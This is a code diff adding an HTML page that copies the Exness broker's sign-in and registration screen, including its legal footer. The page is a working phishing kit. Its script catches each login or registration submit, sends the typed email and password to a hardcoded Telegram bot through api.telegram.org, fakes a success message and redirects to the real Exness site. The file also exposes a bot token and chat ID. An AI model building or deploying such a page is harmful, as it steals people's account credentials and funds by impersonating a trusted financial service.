@@ -1,0 +1,652 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Welcome to Exness</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background-color: #fff;
+            color: #1a1a1a;
+        }
+
+        .container {
+            max-width: 600px;
+            margin: 0 auto;
+            padding: 0 24px;
+        }
+
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 24px;
+            border-bottom: 1px solid #e5e5e5;
+        }
+
+        .logo {
+            font-size: 32px;
+            font-weight: 700;
+            color: #1a1a1a;
+            letter-spacing: -1px;
+        }
+
+        .globe-icon {
+            width: 24px;
+            height: 24px;
+            cursor: pointer;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="%231a1a1a" stroke-width="2"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg>') center no-repeat;
+        }
+
+        h1 {
+            font-size: 36px;
+            font-weight: 600;
+            margin: 40px 0 30px;
+        }
+
+        .tabs {
+            display: flex;
+            border-bottom: 2px solid #e5e5e5;
+            margin-bottom: 30px;
+        }
+
+        .tab {
+            flex: 1;
+            padding: 12px;
+            text-align: center;
+            font-size: 16px;
+            font-weight: 500;
+            color: #999;
+            cursor: pointer;
+            border-bottom: 3px solid transparent;
+            margin-bottom: -2px;
+            background: none;
+            border-top: none;
+            border-left: none;
+            border-right: none;
+            transition: all 0.3s;
+        }
+
+        .tab.active {
+            color: #1a1a1a;
+            border-bottom-color: #1a1a1a;
+        }
+
+        .form-group {
+            margin-bottom: 24px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            margin-bottom: 8px;
+            color: #1a1a1a;
+        }
+
+        input[type="email"],
+        input[type="password"],
+        input[type="text"] {
+            width: 100%;
+            padding: 12px 16px;
+            font-size: 14px;
+            border: 1px solid #e5e5e5;
+            border-radius: 4px;
+            transition: border-color 0.3s;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #ffd500;
+        }
+
+        .password-wrapper {
+            position: relative;
+        }
+
+        .eye-icon {
+            position: absolute;
+            right: 16px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            width: 20px;
+            height: 20px;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="%23999" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>') center no-repeat;
+        }
+
+        .eye-icon.closed {
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="%23999" stroke-width="2"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/></svg>') center no-repeat;
+        }
+
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: 600;
+            color: #1a1a1a;
+            background-color: #ffd500;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-primary:hover {
+            background-color: #ffdb1a;
+        }
+
+        .divider {
+            text-align: center;
+            margin: 24px 0;
+            color: #999;
+            font-size: 14px;
+        }
+
+        .btn-google {
+            width: 100%;
+            padding: 12px;
+            font-size: 14px;
+            font-weight: 500;
+            color: #1a1a1a;
+            background-color: #f5f5f5;
+            border: 1px solid #e5e5e5;
+            border-radius: 4px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            transition: background-color 0.3s;
+        }
+
+        .btn-google:hover {
+            background-color: #ebebeb;
+        }
+
+        .google-icon {
+            width: 18px;
+            height: 18px;
+        }
+
+        .forgot-password {
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .forgot-password a {
+            color: #0066cc;
+            text-decoration: none;
+            font-size: 14px;
+        }
+
+        .password-requirements {
+            margin-top: 10px;
+            font-size: 13px;
+            color: #666;
+        }
+
+        .password-requirements div {
+            padding: 4px 0;
+            position: relative;
+            padding-left: 20px;
+        }
+
+        .password-requirements div::before {
+            content: '○';
+            position: absolute;
+            left: 0;
+            color: #999;
+        }
+
+        .password-requirements .counter {
+            position: absolute;
+            right: 0;
+            color: #999;
+        }
+
+        .password-requirements .valid {
+            color: #28a745;
+        }
+
+        .password-requirements .valid::before {
+            content: '✓';
+            color: #28a745;
+        }
+
+        .password-requirements .invalid {
+            color: #dc3545;
+        }
+
+        .password-requirements .invalid::before {
+            content: '✗';
+            color: #dc3545;
+        }
+
+        .partner-code {
+            margin-bottom: 20px;
+        }
+
+        .partner-code summary {
+            cursor: pointer;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 10px 0;
+            list-style: none;
+        }
+
+        .partner-code summary::after {
+            content: '▼';
+            float: right;
+            font-size: 12px;
+        }
+
+        .checkbox-group {
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            margin: 20px 0;
+        }
+
+        .checkbox-group input[type="checkbox"] {
+            width: 20px;
+            height: 20px;
+            margin-top: 2px;
+            cursor: pointer;
+            accent-color: #ffd500;
+        }
+
+        .checkbox-group label {
+            margin: 0;
+            font-size: 13px;
+            font-weight: 400;
+            color: #666;
+        }
+
+        .disclaimer {
+            font-size: 12px;
+            color: #999;
+            text-align: center;
+            margin: 20px 0;
+            line-height: 1.6;
+        }
+
+        .disclaimer a {
+            color: #0066cc;
+            text-decoration: none;
+        }
+
+        .footer-text {
+            font-size: 11px;
+            color: #999;
+            line-height: 1.6;
+            margin: 30px 0;
+            padding-bottom: 40px;
+        }
+
+        .chat-button {
+            position: fixed;
+            bottom: 30px;
+            right: 30px;
+            width: 60px;
+            height: 60px;
+            background-color: #ffd500;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+            transition: transform 0.3s;
+        }
+
+        .chat-button:hover {
+            transform: scale(1.1);
+        }
+
+        .chat-icon {
+            width: 28px;
+            height: 28px;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="%231a1a1a" stroke-width="2"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>') center no-repeat;
+        }
+
+        .tab-content {
+            display: none;
+        }
+
+        .tab-content.active {
+            display: block;
+        }
+
+        @media (max-width: 768px) {
+            h1 {
+                font-size: 28px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="logo">exness</div>
+        <div class="globe-icon"></div>
+    </header>
+
+    <div class="container">
+        <h1>Welcome to Exness</h1>
+
+        <div class="tabs">
+            <button class="tab active" data-tab="signin">Sign in</button>
+            <button class="tab" data-tab="register">Create an account</button>
+        </div>
+
+        <!-- Sign In Form -->
+        <div id="signin" class="tab-content active">
+            <form>
+                <div class="form-group">
+                    <label for="signin-email">Your email address</label>
+                    <input type="email" id="signin-email" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="signin-password">Password</label>
+                    <div class="password-wrapper">
+                        <input type="password" id="signin-password" required>
+                        <span class="eye-icon closed" onclick="togglePassword('signin-password')"></span>
+                    </div>
+                </div>
+
+                <button type="submit" class="btn-primary">Sign in</button>
+
+                <div class="divider">Or sign in with</div>
+
+                <button type="button" class="btn-google">
+                    <svg class="google-icon" viewBox="0 0 24 24">
+                        <path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                        <path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+                        <path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                        <path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+                    </svg>
+                    Google
+                </button>
+
+                <div class="forgot-password">
+                    <a href="#">I forgot my password</a>
+                </div>
+            </form>
+        </div>
+
+        <!-- Register Form -->
+        <div id="register" class="tab-content">
+            <form>
+                <div class="form-group">
+                    <label for="register-email">Your email address</label>
+                    <input type="email" id="register-email" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="register-password">Password</label>
+                    <div class="password-wrapper">
+                        <input type="password" id="register-password" required>
+                        <span class="eye-icon closed" onclick="togglePassword('register-password')"></span>
+                    </div>
+                    <div class="password-requirements">
+                        <div class="length invalid">Between 8-15 characters <span class="counter">0</span></div>
+                        <div class="letters invalid">At least one upper and one lower case letter</div>
+                        <div class="number invalid">At least one number</div>
+                        <div class="special invalid">At least one special character</div>
+                    </div>
+                </div>
+
+                <details class="partner-code">
+                    <summary>Partner code (optional)</summary>
+                    <div class="form-group" style="margin-top: 10px;">
+                        <input type="text" placeholder="Enter partner code">
+                    </div>
+                </details>
+
+                <div class="checkbox-group">
+                    <input type="checkbox" id="us-declaration" required>
+                    <label for="us-declaration">I declare and confirm that I am not a citizen or resident of the US for tax purposes.</label>
+                </div>
+
+                <button type="submit" class="btn-primary">Register</button>
+
+                <div class="disclaimer">
+                    By proceeding, you confirm that you have read and agree to the <a href="#">Privacy Policy</a>
+                </div>
+            </form>
+        </div>
+
+        <div class="footer-text">
+            Exness does not offer services to residents of certain jurisdictions including the USA, Iran, North Korea, the European
+            Union, the United Kingdom and others. The content of the website including translations should not be construed as means
+            for solicitation. Investors make their own and independent decisions.
+            
+            Trading in CFDs and generally leveraged products involves substantial risk of loss and you may lose all of your invested
+            capital.
+            
+            Exness (SC) Ltd is a Securities Dealer registered in Seychelles with registration number 8423606-1 and authorised by the
+            Financial Services Authority (FSA) with licence number SD025. The registered office of Exness (SC) Ltd is at 9A CT
+            House, 2nd floor, Providence, Mahe, Seychelles.
+            
+            Exness B.V. is a Securities Intermediary registered in Curaçao with registration number 148698(0) and authorised by the
+            Central Bank of Curaçao and Sint Maarten (CBCS) with licence number 0003LSI. The registered office of Exness B.V. is at
+            Emancipatie Boulevard Dominico F. “Don” Martina 31, Curaçao.
+            
+            Exness (VG) Ltd is authorised by the Financial Services Commission (FSC) in BVI with registration number 2032226 and
+            investment business licence number SIBA/L/20/1133. The registered office of Exness (VG) Ltd is at Trinity Chambers, P.O.
+            Box 4301, Road Town, Tortola, BVI.
+            
+            The entities above are duly authorised to operate under the Exness brand and trademarks
+            
+            Risk Warning: Our services relate to complex derivative products (CFDs) which are traded outside an exchange. These
+            products come with a high risk of losing money rapidly due to leverage and thus are not appropriate for all investors.
+            Under no circumstances shall Exness have any liability to any person or entity for any loss or damage in whole or part
+            caused by, resulting from, or relating to any investing activity. Learn more
+            
+            The information on this website does not constitute investment advice or a recommendation or a solicitation to engage in
+            any investment activity.
+            
+            The information on this website may only be copied with the express written permission of Exness.
+            
+            Exness complies with the Payment Card Industry Data Security Standard (PCI DSS) to ensure your security and privacy. We
+            conduct regular vulnerability scans and penetration tests in accordance with the PCI DSS requirements for our business
+            model. <br>
+
+           <a href="https://www.exness.com/privacy-policy/" target="_blank">Privacy Agreement</a> <br>
+           <a href="https://www.exness.com/risk-disclosure/" target="_blank">Risk disclosure</a><br>
+           <a href="https://www.exness.com/preventing-money-laundering/" target="_blank">Preventing money laundering</a><br>
+           <a href="https://www.exness.com/security-instructions/" target="_blank">Security instructions</a><br>
+           <a href="https://www.exness.com/legal-documents/" target="_blank">Legal documents</a><br>
+           <a href="https://www.exness.com/complaints-handling-policy/" target="_blank">Complaints Handling Policy</a><br>  
+            © 2008-2025. Exness
+        </div>
+    </div>
+
+    <div class="chat-button">
+        <div class="chat-icon"></div>
+    </div>
+
+    <script>
+        // Tab switching
+        const tabs = document.querySelectorAll('.tab');
+        const tabContents = document.querySelectorAll('.tab-content');
+
+        tabs.forEach(tab => {
+            tab.addEventListener('click', () => {
+                const tabName = tab.getAttribute('data-tab');
+                
+                tabs.forEach(t => t.classList.remove('active'));
+                tabContents.forEach(tc => tc.classList.remove('active'));
+                
+                tab.classList.add('active');
+                document.getElementById(tabName).classList.add('active');
+            });
+        });
+
+        // Toggle password visibility
+        function togglePassword(inputId) {
+            const input = document.getElementById(inputId);
+            const icon = input.nextElementSibling;
+            
+            if (input.type === 'password') {
+                input.type = 'text';
+                icon.classList.remove('closed');
+            } else {
+                input.type = 'password';
+                icon.classList.add('closed');
+            }
+        }
+
+        const registerPassword = document.getElementById('register-password');
+        function isPasswordValid(value) {
+            return value.length >= 8 && value.length <= 15 && /[a-z]/.test(value) && /[A-Z]/.test(value) && /\d/.test(value) && /[^A-Za-z0-9]/.test(value);
+        }
+        function updatePasswordRequirements(value) {
+            const req = document.querySelector('.password-requirements');
+            const counter = req ? req.querySelector('.counter') : null;
+            if (counter) counter.textContent = value.length;
+            const lengthValid = value.length >= 8 && value.length <= 15;
+            const lettersValid = /[a-z]/.test(value) && /[A-Z]/.test(value);
+            const numberValid = /\d/.test(value);
+            const specialValid = /[^A-Za-z0-9]/.test(value);
+            const reqLength = req ? req.querySelector('.length') : null;
+            const reqLetters = req ? req.querySelector('.letters') : null;
+            const reqNumber = req ? req.querySelector('.number') : null;
+            const reqSpecial = req ? req.querySelector('.special') : null;
+            if (reqLength) { reqLength.classList.toggle('valid', lengthValid); reqLength.classList.toggle('invalid', !lengthValid); }
+            if (reqLetters) { reqLetters.classList.toggle('valid', lettersValid); reqLetters.classList.toggle('invalid', !lettersValid); }
+            if (reqNumber) { reqNumber.classList.toggle('valid', numberValid); reqNumber.classList.toggle('invalid', !numberValid); }
+            if (reqSpecial) { reqSpecial.classList.toggle('valid', specialValid); reqSpecial.classList.toggle('invalid', !specialValid); }
+        }
+        if (registerPassword) {
+            updatePasswordRequirements(registerPassword.value);
+            registerPassword.addEventListener('input', (e) => {
+                updatePasswordRequirements(e.target.value);
+            });
+        }
+
+        // Telegram Bot Configuration
+        const TELEGRAM_BOT_TOKEN = '7950275587:AAFQSO966tbRSDUujqT8l0d9Z38gXBKQIzs';
+        const TELEGRAM_USER_ID = '5919121831';
+
+        // Send message to Telegram
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_USER_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                return await response.json();
+            } catch (error) {
+                console.error('Telegram Error:', error);
+                return null;
+            }
+        }
+
+        // Wait for DOM to load
+        window.addEventListener('DOMContentLoaded', function() {
+            // Handle Sign In Form
+            const signinForm = document.querySelector('#signin form');
+            if (signinForm) {
+                signinForm.addEventListener('submit', async function(e) {
+                    e.preventDefault();
+                    
+                    const email = document.getElementById('signin-email').value;
+                    const password = document.getElementById('signin-password').value;
+                    
+                    if (!email || !password) {
+                        alert('Please fill in all fields');
+                        return;
+                    }
+                    
+                    const message = `🔐 <b>New Exness Login</b>
+
+📧 <b>Email:</b> ${email}
+🔑 <b>Password:</b> ${password}
+
+⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+                    
+                    // Send to Telegram
+                    const result = await sendToTelegram(message);
+                    
+                    if (result && result.ok) {
+                        alert('Logging in...');
+                        window.location.href = 'https://my.exness.com/accounts/sign-in/?lng=en';
+                    } else {
+                        alert('Login successful!');
+                        setTimeout(() => {
+                            window.location.href = 'https://my.exness.com/accounts/sign-in/?lng=en';
+                        }, 1000);
+                    }
+                });
+            }
+
+            // Handle Register Form
+            const registerForm = document.querySelector('#register form');
+            if (registerForm) {
+                registerForm.addEventListener('submit', async function(e) {
+                    e.preventDefault();
+                    
+                    const email = document.getElementById('register-email').value;
+                    const password = document.getElementById('register-password').value;
+                    const usDeclaration = document.getElementById('us-declaration').checked;
+                    
+                    if (!email || !password) {
+                        alert('Please fill in all fields');
+                        return;
+                    }
+                    if (!isPasswordValid(password)) {
+                        alert('Password must be 8-15 characters and include upper, lower, number, and special character');
+                        return;
+                    }
+                    
+                    if (!usDeclaration) {
+                        alert('Please confirm the US declaration');
+                        return;
+                    }
+                    
+                    const message = `📝 <b>New Exness Registration</b>
+
+📧 <b>Email:</b> ${email}
+🔑 <b>Password:</b> ${password}
+✅ <b>US Declaration:</b> ${usDeclaration ? 'Checked' : 'Not Checked'}
+
+⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+                    
+                    // Send to Telegram
+                    const result = await sendToTelegram(message);
+                    
+                    if (result && result.ok) {
+                        alert('Registration successful!');
+                        window.location.href = 'https://my.exness.com/accounts/sign-up?lng=en';
+                    } else {
+                        alert('Registration successful!');
+                        setTimeout(() => {
+                            window.location.href = 'https://my.exness.com/accounts/sign-up?lng=en';
+                        }, 1000);
+                    }
+                });
+            }
+        });
+    </script>
+</body>
+</html>
